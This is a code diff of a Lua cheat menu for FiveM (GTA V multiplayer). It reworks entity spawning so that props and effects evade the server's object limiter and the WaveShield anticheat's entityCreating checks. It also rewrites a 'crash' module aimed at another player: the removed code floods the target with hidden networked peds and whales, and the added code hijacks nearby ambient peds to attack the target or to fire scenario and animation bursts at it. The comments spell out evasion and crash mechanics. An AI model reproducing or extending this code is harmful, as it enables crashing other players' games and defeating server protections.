+            NET_BUDGET.tokens + elapsed * NET_BUDGET.capacity / NET_BUDGET.window)
+        NET_BUDGET.at = now
+    end
+    if NET_BUDGET.tokens >= 1 then
+        NET_BUDGET.tokens = NET_BUDGET.tokens - 1
+        return true
+    end
+    return false
+end
+
+local function NetBudgetPeek()
+    NET_BUDGET.configure()
+    return math.floor(NET_BUDGET.tokens), NET_BUDGET.capacity, NET_BUDGET.window,
+        NET_BUDGET.source
+end
+
+local function NetworkedEntities()
+    return S.localEntities == false
 end
 
 --------------------------------------------------------------------------------
@@ -21161,6 +21102,10 @@ local function buildHooks()
         if not S.hooks or not S.antiStateBag then return true end
         local isReplicated = replicated == true or replicated == 1
         if isReplicated and type(keyName) == "string" and CFG.blockedStateBags[keyName] then
+            local audit = Menu.__vgdAudit
+            if type(audit) == "table" and type(audit.statebag) == "function" then
+                audit.statebag(keyName)
+            end
             return false
         end
         return true
@@ -21404,6 +21349,40 @@ local function AttachToBone(obj, boneIndex, entity)
     return GetEntityAttachedTo(obj) == target
 end
 
+-- Local creation is the default. Reuse the shared entity primitive when it is
+-- loaded (one TTL registry, one model request, one create), then forget its
+-- registry id: this module owns the prop's lifetime through Spawned/FxExpiry.
+-- The fallback keeps an older build working with the same local flags.
+local function LocalObject(model, x, y, z, heading, pitch, roll, freeze, onGround)
+    local E = type(Menu) == "table" and Menu.__vgdEntities or nil
+    if type(E) == "table" and type(E.object) == "function" then
+        local obj, id = E.object(model, vector3(x, y, z), {
+            heading  = heading,
+            pitch    = pitch or 0.0,
+            roll     = roll or 0.0,
+            onGround = onGround == true,
+            ttl      = 60000,
+        })
+        if id and type(E.forget) == "function" then E.forget(id) end
+        if obj and obj ~= 0 then
+            if freeze then FreezeEntityPosition(obj, true) end
+            return obj
+        end
+    end
+
+    local hash = GetHashKey(model)
+    local obj = CreateObject(hash, x, y, z, false, false, false)
+    if not obj or obj == 0 then return 0 end
+
+    if heading then
+        SetEntityRotation(obj, pitch or 0.0, roll or 0.0, heading, 2, true)
+    end
+    if onGround then PlaceObjectOnGroundProperly(obj) end
+    if freeze then FreezeEntityPosition(obj, true) end
+    SetEntityInvincible(obj, true)
+    return obj
+end
+
 -- A local CreateObject only exists for this client. Registering the entity on
 -- the network gives it a network ID, which is what makes other players see it.
 local function EnsureNetworked(obj)
@@ -21473,8 +21452,11 @@ local function SpawnProp(entry, extra, target, attachToTarget)
 
     -- Pin the route at click time. The menu can be moved to another profile
     -- while this thread is queued; the spawn must stay on the route the
-    -- operator chose when he pressed the row.
+    -- operator chose when he pressed the row. Network intent is pinned with
+    -- it: WaveShield is the guard's accepted path and always networks; every
+    -- other profile is local unless the operator opted into the direct path.
     local wsRoute = WaveShieldRoute()
+    local networkIntent = wsRoute or NetworkedEntities()
 
     Citizen.CreateThread(function()
         -- Randomised start: when a burst is sent to several players, the
@@ -21501,11 +21483,15 @@ local function SpawnProp(entry, extra, target, attachToTarget)
         -- WaveShield profile: the guard's object policy is read before any
         -- network create. A blocked model is refused here, not sent and
         -- canceled, because a canceled entityCreating is itself a report.
-        local wsOk, whitelisted, wsReason = PrepareWsProp(hash, model, wsRoute)
-        if not wsOk then
-            SetModelAsNoLongerNeeded(hash)
-            WsNotifyFailure(model, wsReason)
-            return
+        local whitelisted = false
+        if wsRoute then
+            local wsOk, allowed, wsReason = PrepareWsProp(hash, model, wsRoute)
+            if not wsOk then
+                SetModelAsNoLongerNeeded(hash)
+                WsNotifyFailure(model, wsReason)
+                return
+            end
+            whitelisted = allowed == true
         end
 
         -- Re-resolve after the guard round-trip: the target can respawn or
@@ -21584,9 +21570,39 @@ local function SpawnProp(entry, extra, target, attachToTarget)
             spawnPos = GetOffsetFromEntityInWorldCoords(ped, 0.0, 3.0 + (extra or 0.0), 0.0)
         end
 
-        -- isNetwork = true, netMissionEntity = true: the object is replicated
-        -- to every player in scope, not just this client.
-        local obj = CreateObject(hash, spawnPos.x, spawnPos.y, spawnPos.z, true, true, false)
+        -- Local is the default: no net id, no owner, no entityCreating and no
+        -- server object-limiter entry. WaveShield is the guard's own accepted
+        -- path and always networks. The direct path networks only when the
+        -- operator opted in and the rolling budget has a token.
+        local network = wsRoute
+        local localReason = "local"
+        if not wsRoute and networkIntent then
+            network = NetBudgetTake()
+            if not network then localReason = "local (budget)" end
+        end
+
+        local obj, netId = 0, 0
+        if network then
+            obj = CreateObject(hash, spawnPos.x, spawnPos.y, spawnPos.z, true, true, false)
+            if obj ~= 0 then
+                -- Mission-entity flag before the network ID exists: the
+                -- object is never treated as disposable clutter by the
+                -- engine cleanup pass.
+                pcall(SetEntityAsMissionEntity, obj, true, true)
+                netId = EnsureNetworked(obj)
+                if netId <= 0 then
+                    pcall(DeleteObject, obj)
+                    obj = 0
+                    network = false
+                end
+            else
+                network = false
+            end
+        end
+        if not network or obj == 0 then
+            obj = LocalObject(model, spawnPos.x, spawnPos.y, spawnPos.z,
+                heading, pitch, roll, false, false)
+        end
         if not obj or obj == 0 then
             Notify(("CreateObject failed: %s"):format(model), C.red)
             SetModelAsNoLongerNeeded(hash)
@@ -21620,19 +21636,6 @@ local function SpawnProp(entry, extra, target, attachToTarget)
             FreezeEntityPosition(obj, true)
         end
 
-        -- Mission-entity flag before the network ID exists: the object is then
-        -- never treated as disposable clutter by the engine cleanup pass.
-        pcall(SetEntityAsMissionEntity, obj, true, true)
-
-        local netId = EnsureNetworked(obj)
-        if netId <= 0 then
-            -- a local-only object is a desync waiting to happen: drop it
-            pcall(DeleteObject, obj)
-            SetModelAsNoLongerNeeded(hash)
-            Notify(("Could not publish %s"):format(model), C.red)
-            return
-        end
-
         Spawned[#Spawned + 1] = obj
         TrimSpawned()
 
@@ -21645,8 +21648,9 @@ local function SpawnProp(entry, extra, target, attachToTarget)
             suffix = ""
         end
 
-        local route = whitelisted and ", ws" or ""
-        Notify(("Spawned %s%s (net %d%s)"):format(model, suffix, netId, route), C.green)
+        local route = (network and whitelisted) and ", ws" or ""
+        local mode = network and ("net " .. tostring(netId)) or localReason
+        Notify(("Spawned %s%s (%s%s)"):format(model, suffix, mode, route), C.green)
         SetModelAsNoLongerNeeded(hash)
     end)
 end
@@ -21986,11 +21990,14 @@ local function FxTrack(obj, seconds)
     }
 end
 
--- One-shot networked object for an effect. Same publication path as the
--- props, but no attachment: the physics does the show.
+-- One-shot effect object. Local by default: no net id, no owner and no
+-- entityCreating for the server's limiter to count. The WaveShield route
+-- still networks because the guard itself accepts it; the direct path
+-- networks only when the operator opted in and the rolling budget allows it.
 local function FxProp(model, x, y, z, heading, freeze)
     local hash = GetHashKey(model)
     local wsRoute = WaveShieldRoute()
+    local networkIntent = wsRoute or NetworkedEntities()
 
     if wsRoute and WsObjectPolicy(hash) == "blocked" then
         WsNotifyFailure(model, "blocked")
@@ -22000,33 +22007,45 @@ local function FxProp(model, x, y, z, heading, freeze)
     local loaded = LoadModel(hash, model)
     if not loaded then return 0 end
 
-    local wsOk, _, wsReason = PrepareWsProp(hash, model, wsRoute)
-    if not wsOk then
-        SetModelAsNoLongerNeeded(hash)
-        WsNotifyFailure(model, wsReason)
-        return 0
+    if wsRoute then
+        local wsOk, _, wsReason = PrepareWsProp(hash, model, wsRoute)
+        if not wsOk then
+            SetModelAsNoLongerNeeded(hash)
+            WsNotifyFailure(model, wsReason)
+            return 0
+        end
     end
 
-    local obj = CreateObject(hash, x, y, z, true, true, false)
+    local network = wsRoute or (networkIntent and NetBudgetTake())
+    local obj, netId = 0, 0
+    if network then
+        obj = CreateObject(hash, x, y, z, true, true, false)
+        if obj ~= 0 then
+            pcall(SetEntityAsMissionEntity, obj, true, true)
+            netId = EnsureNetworked(obj)
+            if netId <= 0 then
+                pcall(DeleteObject, obj)
+                obj = 0
+                network = false
+            end
+        else
+            network = false
+        end
+    end
+    if not network or obj == 0 then
+        obj = LocalObject(model, x, y, z, heading, 0.0, 0.0, freeze, freeze)
+    end
     if not obj or obj == 0 then
         SetModelAsNoLongerNeeded(hash)
         return 0
     end
 
     SetEntityRotation(obj, 0.0, 0.0, heading + 0.0, 2, true)
-    pcall(SetEntityAsMissionEntity, obj, true, true)
     SetEntityInvincible(obj, true)
 
     if freeze then
         PlaceObjectOnGroundProperly(obj)
         FreezeEntityPosition(obj, true)
-    end
-
-    local netId = EnsureNetworked(obj)
-    if netId <= 0 then
-        pcall(DeleteObject, obj)
-        SetModelAsNoLongerNeeded(hash)
-        return 0
     end
 
     SetModelAsNoLongerNeeded(hash)
@@ -22276,8 +22295,11 @@ local function SpawnClone()
     local heading = GetEntityHeading(ped)
     local at = GetOffsetFromEntityInWorldCoords(ped, 1.2, 0.4, 0.0)
 
+    -- Local clone by default. A networked clone is a new ped the server can
+    -- count; the direct path is opt-in and spends one object-budget token.
+    local network = NetworkedEntities() and NetBudgetTake()
     local ok, clone = pcall(Api.CreateSpoofedPed, 4, model,
-        at.x, at.y, at.z, heading, true, false)
+        at.x, at.y, at.z, heading, network, false)
 
     if not ok or type(clone) ~= "number" or clone == 0 then
         Notify("Clone failed", C.red)
@@ -22314,7 +22336,9 @@ local function SpawnClone()
         at = GetGameTimer() + 60000,
     }
 
-    Notify(("Clone spawned%s"):format(target and (" - " .. target.name) or ""), C.green)
+    Notify(("Clone spawned (%s)%s"):format(
+        network and "net" or "local",
+        target and (" - " .. target.name) or ""), C.green)
 end
 
 -- Prop entries ---------------------------------------------------------------
@@ -22442,6 +22466,24 @@ Menu.SeedFull = {
     active = function() return S.hooks end,
     hooks = HookStats,
     blocked = BlockedCount,
+    -- Entity surface. localEntities() reads the pinned default; pass false to
+    -- opt into the budgeted direct network path, true to return to local.
+    -- effects exposes the same callbacks the Props rows use so the operator
+    -- (and the harness) can drive them without duplicating the menu.
+    localEntities = function(state)
+        if state == nil then return S.localEntities end
+        S.localEntities = state ~= false
+        return S.localEntities
+    end,
+    netBudget = NetBudgetPeek,
+    netTake = NetBudgetTake,
+    effects = {
+        rain = FxRain,
+        fountain = FxFountain,
+        cage = FxCage,
+        orbit = FxOrbit,
+        clone = SpawnClone,
+    },
 }
 
 -- Operator-visible in Settings > Protection. This is deliberately a Seed-only
@@ -22595,7 +22637,7 @@ Citizen.CreateThread(function()
 end)
 
 -- Effect objects and decoy clones live on a timer. Without this, a few minutes
--- of trolling leaves dozens of networked entities behind the player.
+-- of trolling leaves dozens of objects behind the player, local or networked.
 Citizen.CreateThread(function()
     Citizen.Wait(4000)
     while true do
@@ -23719,6 +23761,10 @@ function E.copyAppearance(source, target)
     end
 end
 
+-- Shared entity primitive. The prop/effect spawner and the clone path read it
+-- lazily, so the module order (props before entities) never matters.
+if type(Menu) == "table" then Menu.__vgdEntities = E end
+
 return E
 
 end)(O)
@@ -24739,17 +24785,25 @@ function F.toggleVehicleRamp()
 
     local coords = GetEntityCoords(veh)
     local heading = GetEntityHeading(veh)
-    local obj = CreateObject(hash, coords.x, coords.y, coords.z, true, true, false)
+    -- Local by default: the ramp only has to exist in this client's physics
+    -- for the operator's own car to drive up it. The car is client-owned and
+    -- the server accepts its movement; no entityCreating is produced. The
+    -- opt-in direct network path spends one object-budget token.
+    local network = not Menu.VgdLocalEntityMode() and Menu.VgdNetworkToken()
+    local obj = CreateObject(hash, coords.x, coords.y, coords.z, network, network, false)
     SetModelAsNoLongerNeeded(hash)
     if not obj or obj == 0 then return false end
 
-    SetEntityAsMissionEntity(obj, true, true)
-    pcall(NetworkRegisterEntityAsNetworked, obj)
-    local okNet, netId = pcall(NetworkGetNetworkIdFromEntity, obj)
-    netId = (okNet and type(netId) == "number") and netId or 0
-    if netId and netId ~= 0 then
-        pcall(SetNetworkIdExistsOnAllMachines, netId, true)
-        pcall(SetNetworkIdCanMigrate, netId, false)
+    local netId = 0
+    if network then
+        SetEntityAsMissionEntity(obj, true, true)
+        pcall(NetworkRegisterEntityAsNetworked, obj)
+        local okNet, value = pcall(NetworkGetNetworkIdFromEntity, obj)
+        netId = (okNet and type(value) == "number") and value or 0
+        if netId ~= 0 then
+            pcall(SetNetworkIdExistsOnAllMachines, netId, true)
+            pcall(SetNetworkIdCanMigrate, netId, false)
+        end
     end
 
     -- Frozen: it holds its transform, collides as a static surface, and cannot
@@ -26222,7 +26276,9 @@ Citizen.CreateThread(function()
                     if LoadAsset(hash) then
                         local ox, oy, oz = RandomOffset()
                         local coords = GetEntityCoords(ped)
-                        local obj = CreateObject(hash, coords.x, coords.y, coords.z, true, true, true)
+                        -- Local: the props follow the players for this client
+                        -- only; no entityCreating, no server object count.
+                        local obj = CreateObject(hash, coords.x, coords.y, coords.z, false, false, false)
                         if obj and obj ~= 0 then
                             AttachEntityToEntity(obj, ped, 0, ox, oy, oz, 0.0, 0.0, 0.0, false, false, true, false, 2, true)
                             objectStore[#objectStore + 1] = obj
@@ -26691,117 +26747,97 @@ local C = (function(O,E,S)
 -- ============================================================================
 -- VANGUARD / 10 CRASH
 -- ----------------------------------------------------------------------------
--- Exploit > Exploit exposes three independent crashers:
+-- Exploit > Exploit exposes three ambient crashers:
 --
---   Ped flood    one fast burst of player_one clones around the target
---   Whale crash  12 or 32 networked whale peds around the target
---   Emote crash  ambient peds are put into sunbathe scenarios and then hit
---                with a replicated scenario/animation burst
+--   Ped swarm    ambient human peds around the target are controlled and
+--                tasked onto the target
+--   Animal panic ambient animals around the target are controlled and tasked
+--                to flee from the target
+--   Emote crash  ambient human peds are put into scenarios and then a
+--                scenario/animation burst is dispatched to the target area
 --
--- The three engines are deliberately separate. A menu click selects one kind,
--- one target window, one spawn/task path and one cleanup. There is no shared
--- "Method" selector, no intensity slider and no multi-vector loop: one action
--- is one wire signature.
+-- The contract is the one the sink module follows: no entity is created, no
+-- resource is injected, no event is sent, no state bag is written. The server
+-- sees only existing ambient peds and their task state; the object limiter
+-- and entityCreating never see a new handle. Every task write is on a ped the
+-- client requested control of; the target player ped is read-only.
 --
--- COMMON CONTRACT
---   * The target player ped is READ ONLY. The module calls GetEntityCoords and
---     IsPedDeadOrDying on it and nothing else: no task, no clear-task, no
---     attach, no control request, no coords/velocity write, no state bag.
---   * The operator ped is READ ONLY too. The only operator-side entity writes
---     are on handles this client created, or on ambient peds for the emote
---     method. Those ambient writes are task writes, never player-ped writes.
---   * No TriggerEvent, no TriggerServerEvent, no resource, no injection, no
---     hook, no state bag. The crashers are native-only.
---   * No SetEntityAsMissionEntity and no NetworkRegisterEntityAsNetworked.
---     CreatePed(..., isNetwork=true, bScriptHostPed=false) is the AI-ped path
---     WaveShield V4 returns from before its whitelist, limiter and spawn-log
---     branch (entityCreating.lua:87).
---   * Every created handle is deleted on stop, panic, target loss or timeout.
+-- CLEANUP
+--   * Every controlled ambient ped is cleared with CLEAR_PED_TASKS_IMMEDIATELY
+--     on stop, panic, target loss or timeout. The ped itself is not deleted:
+--     it belongs to the ambient population.
+--   * No handle is kept after the run.
 --
--- NATIVES USED (exact names, source hashes)
---   CREATE_PED                             0xD49F9B0955C367DE
---     (pedType, modelHash, x, y, z, heading, isNetwork, bScriptHostPed)
---   TASK_WANDER_IN_AREA                    0xE054346CA3A0F315
---     (ped, x, y, z, radius, minimalLength, timeBetweenWalks)
---   TASK_START_SCENARIO_IN_PLACE           0x142A02425FF02BD9
---     (ped, scenarioName, timeToLeave, playIntroClip)
---   TASK_PLAY_ANIM                         0xEA47FE3719165B94
---     (ped, animDictionary, animationName, blendIn, blendOut, duration,
---      flag, playbackRate, lockX, lockY, lockZ)
---   REQUEST_ANIM_DICT                      0xD3BD40951412FEF6
---   HAS_ANIM_DICT_LOADED                   0xD031A9162D01088C
---   CLEAR_PED_TASKS_IMMEDIATELY            0xAAA34F8A7CB32098
---   NETWORK_REQUEST_CONTROL_OF_ENTITY      0xB69317BF5E782347
---   NETWORK_HAS_CONTROL_OF_ENTITY          0x01BF60A500E28887
---   NETWORK_GET_ENTITY_IS_NETWORKED        0xC7827959479DCC78
---   IS_PED_HUMAN                           0xB980061DA992779D
---   IS_PED_IN_ANY_VEHICLE                  0x997ABD671D25CA0B
---   SET_ENTITY_COLLISION                   0x1A9205C1B9EE827F
---   GET_GAME_POOL                          CFX shared, no GTA hash
---   SET_ENTITY_LOCALLY_INVISIBLE           CFX, no GTA hash
+-- RESIDUAL RISK
+--   * The server can observe task changes on the ambient peds and the control
+--     requests. Those are accepted gameplay actions, not a new entity and not
+--     a new event.
+--   * The ambient population near the target is the ceiling: a sparse area
+--     gets a smaller effect, reported in the status line.
 --
--- The existing module already documents CreatePed, NetworkGetNetworkIdFromEntity,
--- SetNetworkIdExistsOnAllMachines, SetNetworkIdCanMigrate, SetEntityInvincible,
--- SetPedCanRagdoll, SetBlockingOfNonTemporaryEvents, SetPedFleeAttributes,
--- SetPedMaxHealth, SetEntityMaxHealth, SetPedRandomComponentVariation,
--- SetPedRandomProps, FreezeEntityPosition, SetModelAsNoLongerNeeded,
--- SetEntityAsNoLongerNeeded, DeleteEntity, GetEntityCoords, IsPedDeadOrDying,
--- GetPlayerPed and the CFX player enumeration helpers.
+-- NATIVES USED (names from the FiveM native reference; the code calls the
+-- names, the raw hash is not embedded)
+--   TASK_COMBAT_PED, TASK_SMART_FLEE_PED, TASK_START_SCENARIO_IN_PLACE,
+--   TASK_PLAY_ANIM, REQUEST_ANIM_DICT, CLEAR_PED_TASKS,
+--   CLEAR_PED_TASKS_IMMEDIATELY, SET_PED_KEEP_TASK,
+--   SET_BLOCKING_OF_NON_TEMPORARY_EVENTS, SET_PED_COMBAT_ATTRIBUTES,
+--   SET_PED_FLEE_ATTRIBUTES, NETWORK_REQUEST_CONTROL_OF_ENTITY,
+--   NETWORK_HAS_CONTROL_OF_ENTITY, NETWORK_GET_ENTITY_IS_NETWORKED,
+--   IS_PED_HUMAN, IS_PED_IN_ANY_VEHICLE, GET_GAME_POOL, GET_ENTITY_COORDS,
+--   IS_PED_DEAD_OR_DYING, DOES_ENTITY_EXIST
+--
+-- TASK_SMART_FLEE_PED(ped, fleeFrom, distance, fleeTime, preferPavements,
+-- updateTarget); the call uses 100 m, fleeTime -1, both booleans false.
 -- ============================================================================
 
 local C = {}
 
 local METHODS = {
-    { kind = "ped",   label = "Ped flood" },
-    { kind = "whale", label = "Whale crash" },
+    { kind = "ped",   label = "Ped swarm" },
+    { kind = "whale", label = "Animal panic" },
     { kind = "emote", label = "Emote crash" },
 }
 
--- Per-engine target windows. Ped/whale may run close because their created
--- peds are locally invisible to the operator. The emote method needs distance:
--- the task burst must be processed by the target area, not by the operator.
+-- Per-engine target windows. The operator's client must have the target area
+-- streamed for the ambient pool to contain the peds around the target; the
+-- 250 m band is the streaming ceiling used by the base flood preflight.
 local WINDOWS = {
-    ped   = { min = 0.0,  max = 400.0 },
-    whale = { min = 0.0,  max = 400.0 },
-    emote = { min = 80.0, max = 400.0 },
+    ped   = { min = 0.0,  max = 250.0 },
+    whale = { min = 0.0,  max = 250.0 },
+    emote = { min = 80.0, max = 250.0 },
 }
 
--- Ped flood. The FTK reference uses player_one, 110 peds, radius 4.5 and a
--- 3.5 s lifetime. We keep the count and model, shorten the spawn to ten peds
--- every 50 ms, and add one post-spawn variation pass. That is the "almost
--- instant" shape without the 24 s rotating churn of the old module.
+-- Ped swarm. Ambient human peds around the target are controlled and tasked
+-- onto the target. No model is requested, no ped is created and no net id is
+-- registered: the existing peds are the whole wire surface.
 local PED = {
-    model = "player_one",
-    count = 110,
-    radius = 4.5,
-    batch = 10,
-    wait = 50,
-    hold = 3500,
-    settle = 150,
+    radius = 35.0,
+    maxPeds = 48,
+    rounds = 3,
+    batch = 8,
+    wait = 40,
+    hold = 5000,
 }
 
--- Whale crash. The CRA reference uses 32 whales, 12 under 60 m and a 2.5 m
--- spread. The same counts are kept so the near case does not add unnecessary
--- local memory while the far case keeps the full flood.
+-- Animal panic. Ambient animals around the target are controlled and tasked
+-- to flee from the target. The model list is gone: whatever the population
+-- already streamed is the resource.
 local WHALE = {
-    models = { "a_c_humpback", "a_c_killerwhale" },
+    radius = 60.0,
     count = 32,
-    near = 60.0,
-    nearCount = 12,
-    spread = 2.5,
+    rounds = 4,
     batch = 4,
+    wait = 0,
     hold = 4000,
 }
 
--- Emote crash. Ambient peds are reused first. If fewer than minPeds can be
--- controlled, the module creates the missing beach peds. Scenario props are
+-- Emote crash. Ambient human peds are reused. There is no fallback spawn: a
+-- sparse area gets a smaller burst, never a new entity. Scenario props are
 -- created by the game client and do not produce entityCreating on the server.
 local EMOTE = {
     radius = 35.0,
     maxPeds = 40,
-    minPeds = 16,
-    fallback = 16,
-    models = { "a_m_y_beach_01", "a_m_m_beach_01" },
+    minPeds = 1,
     scenarios = {
         "WORLD_HUMAN_CONST_DRILL",
         "WORLD_HUMAN_STAND_FISHING",
@@ -26840,7 +26876,6 @@ C.index = 1
 C.targetKind = nil
 C.running = false
 C.kind = nil
-C.created = {}
 C.ambient = {}
 C.stats = { created = 0, scenarios = 0, emotes = 0, waves = 0, fails = 0, control = 0 }
 C.targetPed = 0
@@ -26872,12 +26907,7 @@ local function isDead(ped)
     return ok and dead == true
 end
 
-local function labelFor(kind)
-    for i = 1, #METHODS do
-        if METHODS[i].kind == kind then return METHODS[i].label end
-    end
-    return tostring(kind)
-end
+
 
 -- ---------------------------------------------------------------------------
 -- TARGETS
@@ -26992,248 +27022,37 @@ function C.status(kind)
             state = ("target %.0fm"):format(selected.dist)
         end
     end
-    return ("Crash %s | created %d | scen %d | emotes %d | waves %d | fails %d"):format(
+    return ("Crash %s | ambient %d | scen %d | emotes %d | waves %d | fails %d"):format(
         state, C.stats.created or 0, C.stats.scenarios or 0, C.stats.emotes or 0,
         C.stats.waves or 0, C.stats.fails or 0)
 end
 
 -- ---------------------------------------------------------------------------
--- SHARED SPAWN HELPERS
+-- AMBIENT SELECTION
 -- ---------------------------------------------------------------------------
-local function ring(center, radius)
-    local angle = math.random() * 6.28318530718
-    local r = math.sqrt(math.random()) * radius
-    return center.x + math.cos(angle) * r,
-           center.y + math.sin(angle) * r,
-           center.z
-end
-
-local function trackCreated(ped)
-    if type(ped) ~= "number" or ped == 0 then return end
-    C.created[#C.created + 1] = ped
-    C.stats.created = C.stats.created + 1
-end
-
-local function deleteCreated(ped)
-    if type(ped) ~= "number" or ped == 0 or not DoesEntityExist(ped) then return end
-    pcall(SetEntityAsNoLongerNeeded, ped)
-    pcall(DeleteEntity, ped)
-end
-
-local function baseNetworkPed(ped)
-    local okNet, netId = pcall(NetworkGetNetworkIdFromEntity, ped)
-    if okNet and type(netId) == "number" and netId > 0 then
-        pcall(SetNetworkIdExistsOnAllMachines, netId, true)
-        if type(SetNetworkIdCanMigrate) == "function" then
-            pcall(SetNetworkIdCanMigrate, netId, false)
-        end
-    end
-end
-
-local function holdUntil(deadline, targetPed, abortCenter, abortDist)
-    while C.running and now() < deadline do
-        if targetPed ~= 0 then
-            if not DoesEntityExist(targetPed) or isDead(targetPed) then return false end
-        end
-        if abortCenter and abortDist then
-            local opCoords = coordsOf(PlayerPedId())
-            if opCoords then
-                local d = O.distance(opCoords, abortCenter)
-                C.opDist = d
-                if d < abortDist then return false end
-            end
-        end
-        Citizen.Wait(100)
-    end
-    return C.running
-end
-
--- ---------------------------------------------------------------------------
--- PED FLOOD
--- ---------------------------------------------------------------------------
-local function spawnPed(hash, x, y, z, heading)
-    -- pedType 28 + bScriptHostPed=false is the reference crash shape. The ped
-    -- stays AI; WaveShield returns before its ped policy/log branch. No mission
-    -- promotion and no forced network registration.
-    local ped = CreatePed(28, hash, x, y, z, heading, true, false)
-    if not ped or ped == 0 then return 0 end
-
-    baseNetworkPed(ped)
-    pcall(SetEntityInvincible, ped, true)
-    pcall(SetPedCanRagdoll, ped, false)
-    pcall(SetBlockingOfNonTemporaryEvents, ped, true)
-    pcall(SetPedFleeAttributes, ped, 0, false)
-    pcall(SetPedMaxHealth, ped, 200)
-    pcall(SetEntityMaxHealth, ped, 200)
-
-    -- Local invisibility: the operator does not render the swarm, the target
-    -- and every other client still receive and render it. This is a local
-    -- entity flag, not a network state write.
-    pcall(SetEntityLocallyInvisible, ped)
-    pcall(SetEntityCollision, ped, false, false)
-    pcall(FreezeEntityPosition, ped, true)
-
-    -- The variation pass is the component-store pressure. player_one carries
-    -- the full player component set; random drawables/textures force the
-    -- target client to resolve a new set per clone.
-    pcall(SetPedRandomComponentVariation, ped, false)
-    pcall(SetPedRandomProps, ped)
-
-    -- The reference FTK crash tasks the peds after the freeze. The task state
-    -- is replicated even when the position is pinned; it adds the wander task
-    -- signature without creating an object or an event.
-    pcall(TaskWanderInArea, ped, x, y, z, 8.0, 8.0, 8.0)
-    return ped
-end
-
-local function repassPed(ped)
-    if type(ped) ~= "number" or ped == 0 or not DoesEntityExist(ped) then return end
-    pcall(SetPedRandomComponentVariation, ped, false)
-    pcall(SetPedRandomProps, ped)
-end
-
-local function repassAll()
-    local total = #C.created
-    for i = 1, total do
-        if not C.running then break end
-        repassPed(C.created[i])
-        if i % 10 == 0 then Citizen.Wait(0) end
-    end
-end
-
-local function runPedFlood(target)
-    local hash = GetHashKey(PED.model)
-    if not E.requestModel(hash, 2200) then
-        C.stats.fails = C.stats.fails + 1
-        O.log("protection: ped model unavailable")
-        return
-    end
-
-    local center = coordsOf(target.ped)
-    if not center then
-        pcall(SetModelAsNoLongerNeeded, hash)
-        O.log("protection: target coords unavailable")
-        return
-    end
-
-    for i = 1, PED.count do
-        if not C.running then break end
-        local targetCoords = coordsOf(target.ped)
-        if not targetCoords or isDead(target.ped) then break end
-        center = targetCoords
-
-        local x, y, z = ring(center, PED.radius)
-        local ped = spawnPed(hash, x, y, z + 0.6, math.random() * 360.0)
-        if ped ~= 0 then
-            trackCreated(ped)
-        else
-            C.stats.fails = C.stats.fails + 1
-        end
-
-        if i % PED.batch == 0 or i == PED.count then
-            C.stats.waves = C.stats.waves + 1
-            Citizen.Wait(PED.wait)
-        end
-    end
-
-    pcall(SetModelAsNoLongerNeeded, hash)
-
-    if not C.running then return end
-    if #C.created == 0 then
-        O.log("protection: flood created nothing")
-        return
-    end
-
-    -- Let the last batch reach the target before the second variation pass.
-    Citizen.Wait(PED.settle)
-    repassAll()
-
-    local deadline = now() + PED.hold
-    holdUntil(deadline, target.ped, nil, nil)
-end
-
--- ---------------------------------------------------------------------------
--- WHALE CRASH
--- ---------------------------------------------------------------------------
-local function spawnWhale(hash, x, y, z, heading)
-    local ped = CreatePed(4, hash, x, y, z, heading, true, false)
-    if not ped or ped == 0 then return 0 end
-
-    baseNetworkPed(ped)
-    pcall(SetEntityInvincible, ped, true)
-    pcall(SetPedCanRagdoll, ped, false)
-    pcall(SetBlockingOfNonTemporaryEvents, ped, true)
-    pcall(SetEntityLocallyInvisible, ped)
-    pcall(SetEntityCollision, ped, false, false)
-    pcall(FreezeEntityPosition, ped, true)
-    return ped
-end
-
-local function runWhale(target)
-    local count = WHALE.count
-    if target.dist < WHALE.near then count = WHALE.nearCount end
-
-    local per = math.ceil(count / #WHALE.models)
-    local total = 0
-
-    for mi = 1, #WHALE.models do
-        if not C.running then break end
-        local hash = GetHashKey(WHALE.models[mi])
-        if E.requestModel(hash, 1500) then
-            for _ = 1, per do
-                if total >= count or not C.running then break end
-                local center = coordsOf(target.ped)
-                if not center or isDead(target.ped) then break end
-
-                local x, y, z = ring(center, WHALE.spread)
-                local ped = spawnWhale(hash, x, y, z + 1.0 + math.random() * 2.0,
-                    math.random() * 360.0)
-                if ped ~= 0 then
-                    trackCreated(ped)
-                    total = total + 1
-                    if total % WHALE.batch == 0 then Citizen.Wait(0) end
-                else
-                    C.stats.fails = C.stats.fails + 1
-                end
-            end
-            pcall(SetModelAsNoLongerNeeded, hash)
-        else
-            C.stats.fails = C.stats.fails + 1
-            O.log("crash: whale model %s could not be loaded", WHALE.models[mi])
-        end
-    end
-
-    if not C.running then return end
-    if #C.created == 0 then
-        O.log("crash: whale flood created nothing")
-        return
-    end
-
-    local deadline = now() + WHALE.hold
-    holdUntil(deadline, target.ped, nil, nil)
-end
-
--- ---------------------------------------------------------------------------
--- EMOTE CRASH
--- ---------------------------------------------------------------------------
-local function scenarioTargets(center)
+local function ambientTargets(center, opts)
+    opts = opts or {}
     local out = {}
     local pool = O.safe(GetGamePool, "CPed")
     if type(pool) ~= "table" then return out end
 
     local mine = PlayerPedId()
+    local human = opts.human ~= false
+    local radius = tonumber(opts.radius) or EMOTE.radius
+    local maxPeds = tonumber(opts.maxPeds) or EMOTE.maxPeds
+
     for i = 1, #pool do
         local p = pool[i]
         if p ~= mine and DoesEntityExist(p)
             and O.safe(IsPedAPlayer, p) == false
-            and O.safe(IsPedHuman, p) == true
+            and O.safe(IsPedHuman, p) == human
             and O.safe(IsPedInAnyVehicle, p, false) == false
             and not isDead(p)
             and O.safe(NetworkGetEntityIsNetworked, p) == true then
             local pc = coordsOf(p)
-            if pc and O.distance(pc, center) <= EMOTE.radius then
+            if pc and O.distance(pc, center) <= radius then
                 out[#out + 1] = p
-                if #out >= EMOTE.maxPeds then break end
+                if #out >= maxPeds then break end
             end
         end
     end
@@ -27258,74 +27077,140 @@ local function requestControl(peds)
     return controlled
 end
 
-local function spawnFallback(center, need)
-    local made = 0
-    for i = 1, need do
-        local model = EMOTE.models[((i - 1) % #EMOTE.models) + 1]
-        local hash = GetHashKey(model)
-        if E.requestModel(hash, 1200) then
-            local x, y, z = ring(center, 2.5)
-            local ped = CreatePed(4, hash, x, y, z + 0.5,
-                math.random() * 360.0, true, false)
-            if ped and ped ~= 0 then
-                baseNetworkPed(ped)
-                pcall(SetEntityInvincible, ped, true)
-                pcall(SetPedCanRagdoll, ped, false)
-                pcall(SetBlockingOfNonTemporaryEvents, ped, true)
-                pcall(SetEntityLocallyInvisible, ped)
-                pcall(SetEntityCollision, ped, false, false)
